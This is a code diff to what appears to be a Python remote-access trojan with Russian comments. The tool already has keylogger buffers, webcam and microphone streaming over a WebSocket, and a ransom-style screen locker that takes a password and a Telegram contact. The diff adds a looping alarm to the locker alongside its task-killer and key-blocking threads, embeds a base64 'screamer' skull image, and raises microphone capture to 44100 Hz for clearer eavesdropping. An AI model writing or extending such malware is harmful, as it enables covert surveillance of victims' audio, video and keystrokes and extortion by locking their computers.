@@ -71,7 +71,7 @@ print(f"[BOOT] ID: {CLIENT_ID}", flush=True)
 ws_conn = None
 ws_loop = None
 ws_lock = threading.Lock()
-_send_queue = queue.Queue(maxsize=300)
+_send_queue = queue.Queue(maxsize=300) # Для текста и управления
 
 _stream_stop_event = threading.Event()
 _mic_stop_event = threading.Event()
@@ -82,6 +82,7 @@ _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
 _locker_window = None
 
+# --- НОРМАЛЬНАЯ КАРТИНКА ДЛЯ СКРИМЕРА (ЧЕРЕП) ---
 SCREAMER_IMG_B64 = "data:image/jpeg;base64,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"
 
 # --- ОТПРАВКА ---
@@ -355,8 +356,27 @@ def run_locker(password, text, tg_contact):
                 except: pass
                 time.sleep(0.1)
 
+    def _alarm():
+        # Звук тревоги
+        base = os.path.dirname(os.path.abspath(sys.argv[0]))
+        ap = os.path.join(base, "alarm.mp3")
+        if os.path.exists(ap) and pygame:
+            try:
+                pygame.mixer.init(); pygame.mixer.music.load(ap); pygame.mixer.music.set_volume(1.0); pygame.mixer.music.play(-1)
+                unlocked.wait(); return
+            except: pass
+        if winsound:
+            while not unlocked.is_set():
+                try:
+                    winsound.Beep(800, 180)
+                    if unlocked.is_set(): break
+                    winsound.Beep(1200, 180)
+                except: pass
+                time.sleep(0.1)
+
     threading.Thread(target=_taskkiller, daemon=True).start()
     threading.Thread(target=_block_keys, daemon=True).start()
+    threading.Thread(target=_alarm, daemon=True).start()
 
     _locker_window.mainloop()
 
@@ -539,14 +559,32 @@ def stream_webcam():
 def stream_mic():
     if sd is None: return
     _mic_stop_event.clear()
+    
+    mic_queue = queue.Queue(maxsize=50)
+    
     def callback(indata, frames, time_info, status):
         if _mic_stop_event.is_set(): return
         try:
+            # Восстанавливаем нормальную частоту дискретизации 44100
             pcm = (indata * 32767).astype(np.int16).tobytes() 
-            send_ws_bin_direct(b"MIC:" + pcm)
+            if not mic_queue.full():
+                mic_queue.put_nowait(pcm)
         except: pass
+        
+    def _mic_sender():
+        while not _mic_stop_event.is_set():
+            try:
+                chunk = mic_queue.get(timeout=0.5)
+                send_ws_bin_direct(b"MIC:" + chunk)
+            except queue.Empty:
+                continue
+            except: pass
+            
+    threading.Thread(target=_mic_sender, daemon=True).start()
+    
     try:
-        with sd.InputStream(channels=1, samplerate=8000, dtype="int16", callback=callback, blocksize=1024, latency='low'):
+        # Возвращаем 44100 Гц для нормального звука
+        with sd.InputStream(channels=1, samplerate=44100, dtype="int16", callback=callback, blocksize=1024, latency='low'):
             while not _mic_stop_event.is_set(): time.sleep(0.1)
     except: pass
 
